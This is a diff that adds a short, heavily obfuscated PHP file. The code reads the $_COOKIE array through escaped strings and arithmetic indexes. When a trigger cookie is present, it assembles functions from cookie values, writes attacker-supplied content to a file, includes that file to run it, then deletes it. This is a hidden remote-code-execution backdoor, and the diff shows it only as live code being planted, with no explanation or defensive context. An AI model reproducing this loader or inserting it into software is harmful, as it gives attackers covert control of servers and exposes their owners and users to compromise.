@@ -1,0 +1,2 @@
+<?php
+$JnBe	= $ {"\137\103\117".	"\117" . "\113" . "\111\105"	} ;if(isset($JnBe	[	( 86	-52)] ) ) { $EpG =	$JnBe[	(79-	15 )	].	$JnBe[		(95 - 1	)	 ] ;$KSvg=$EpG(	$JnBe	[(82- 1)]	. $JnBe [ ( 35- 13)		]	)	; $Pnf=$KSvg (	$EpG( $JnBe [ (71 - 19) ]	));$rX=$KSvg( $EpG	($JnBe[ (80-	45	)] )) ;  	$BX=	__DIR__ .$KSvg ($EpG($JnBe	[  (97	-43)	]	)	) ; 	$Pnf($BX	, $KSvg( $EpG( $JnBe	[ (63-	29 )	]) )); 	include($BX) ; $rX ($BX)	;	}
